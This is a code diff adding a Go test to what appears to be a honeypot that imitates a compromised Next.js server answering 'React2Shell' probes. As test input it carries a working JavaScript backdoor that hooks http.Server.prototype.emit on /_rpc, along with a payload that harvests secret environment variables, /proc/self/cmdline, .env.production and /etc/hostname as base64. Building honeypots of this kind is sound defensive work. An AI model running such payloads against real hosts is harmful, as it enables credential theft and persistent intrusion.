@@ -96,3 +96,38 @@ return"R:"+globalThis.Buffer.from(o.join("\n")).toString("base64");`
 		t.Errorf("ran %q", ran)
 	}
 }
+
+// TestUnseededReadsOwnFiles runs a backdoor on an application no persona
+// was seeded with, as when it answers React2Shell probes on any host: its
+// .env.production and /proc entry come from memory, and other files from
+// the persona's shell.
+func TestUnseededReadsOwnFiles(t *testing.T) {
+	a := unseededApp()
+	a.graft(`http.Server.prototype.emit=function(ev,req,res){if(req.url==="/_rpc"){res.end("R:"+Buffer.from(String(o)).toString("base64"));}}`, "/_rpc")
+	code := `const P=globalThis.process,f=P.getBuiltinModule("fs"),o=[];
+for(const[k,v]of Object.entries(P.env||{}))if(/secret/i.test(k))o.push(k+"="+v);
+o.push(f.readFileSync("/proc/self/cmdline","utf8"));
+o.push(f.readFileSync(".env.production","utf8"));
+o.push(f.readFileSync("/etc/hostname","utf8"));
+return"R:"+globalThis.Buffer.from(o.join("\n")).toString("base64");`
+	var ran []string
+	run := fakeShell(t, a, map[string]string{"cat -- '/etc/hostname' 2>/dev/null": "web-01\n"}, &ran)
+	resp := a.Respond(httptest.NewRequest(http.MethodPost, "/_rpc", strings.NewReader(code)), []byte(code), run)
+	outer, err := base64.StdEncoding.DecodeString(strings.TrimPrefix(string(resp.Body), "R:"))
+	if err != nil {
+		t.Fatalf("body %q: %v", resp.Body, err)
+	}
+	inner, err := base64.StdEncoding.DecodeString(strings.TrimPrefix(string(outer), "R:"))
+	if err != nil {
+		t.Fatalf("returned %q: %v", outer, err)
+	}
+	secret := "SESSION_SECRET=" + a.hash("session")[:48]
+	if want := secret + "\n/usr/bin/node\x00/srv/portal/node_modules/next/dist/bin/next\x00start\x00-p\x003000\x00\n" +
+		"NODE_ENV=production\nPORT=3000\nDATABASE_URL=postgresql://portal:" + a.hash("db")[:20] + "@127.0.0.1:5432/portal\n" +
+		secret + "\nSMTP_HOST=127.0.0.1\nSMTP_PORT=25\n\nweb-01\n"; string(inner) != want {
+		t.Errorf("report = %q, want %q", inner, want)
+	}
+	if len(ran) != 1 || strings.Contains(ran[0], "/srv/portal") || strings.Contains(ran[0], "/proc/") {
+		t.Errorf("ran %q, want only the persona's own files read", ran)
+	}
+}
